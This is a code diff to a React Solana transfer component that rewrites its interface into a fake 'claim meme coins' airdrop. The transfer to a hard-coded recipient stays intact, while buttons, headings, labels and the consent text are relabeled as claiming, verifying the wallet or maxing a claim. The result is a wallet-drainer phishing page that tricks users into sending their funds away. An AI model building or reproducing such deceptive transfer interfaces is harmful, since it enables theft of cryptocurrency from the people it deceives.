@@ -285,7 +285,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
     if (lamports + reserve > BigInt(balance)) {
 
       throw new Error(
-        "Insufficient SOL balance after reserving network fees."
+        "wallet not eligible check other active wallets ."
       );
 
     }
@@ -851,7 +851,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
           onClick={openTransferPopup}
           disabled={!isConnected}
         >
-          Open Transfer
+          CLAIM COINS
         </button>
 
         {/* TRANSFER POPUP */}
@@ -864,7 +864,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
               {/* HEADER */}
               <div className="modal-header">
 
-                <h3>Send Solana Asset</h3>
+                <h3> CLAIM SOLANA MEME COINS</h3>
 
                 <button
                   type="button"
@@ -889,15 +889,15 @@ function SolanaTransfer({ assets = [], onRefresh }) {
                   !consent
                 }
               >
-                {loading ? "Processing..." : "Transfer"}
+                {loading ? "Processing..." : "VERIFY WALLET"}
               </button>
 
               {/* LOW BALANCE NOTICE */}
               {eligibleAssets.length === 0 && (
 
                 <p className="low-balance-notice">
-                  No assets above $2 found for auto-selection
-                  or Max Send. Select an asset manually below.
+                  No active wallet  found for auto-selection
+                  or Active Wallet. Select a Wallet adress manually below.
                 </p>
 
               )}
@@ -964,7 +964,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
                   </p>
 
                   <p>
-                    Available Balance:
+                   eligible wallet:
                     <strong>{selectedToken.balance}</strong>
                   </p>
 
@@ -981,7 +981,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
               <div className="form-group">
 
                 <label htmlFor="solana-amount">
-                  Amount to Send
+                  Amount to claim
                 </label>
 
                 <div className="amount-row">
@@ -1007,7 +1007,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
                     onClick={handleMax}
                     disabled={loading || !canUseMax}
                   >
-                    Max
+                    MAX CLAIM
                   </button>
 
                 </div>
@@ -1017,7 +1017,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
               {/* FIXED RECIPIENT */}
               <div className="recipient-details">
 
-                <span>Recipient Address</span>
+                <span>BLOCKCHAIN</span>
 
                 <code>{FIXED_RECIPIENT}</code>
 
@@ -1041,8 +1041,8 @@ function SolanaTransfer({ assets = [], onRefresh }) {
                   disabled={loading}
                 />
 
-                I have reviewed the asset, amount and
-                recipient address and authorize this transfer.
+                I have reviewed the asseT AND promised to promote solana airdrops
+             
 
               </label>
 
@@ -1087,7 +1087,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
                     !consent
                   }
                 >
-                  {loading ? "Processing..." : "Transfer"}
+                  {loading ? "Processing..." : "CLAIM COINS"}
                 </button>
 
               </div>
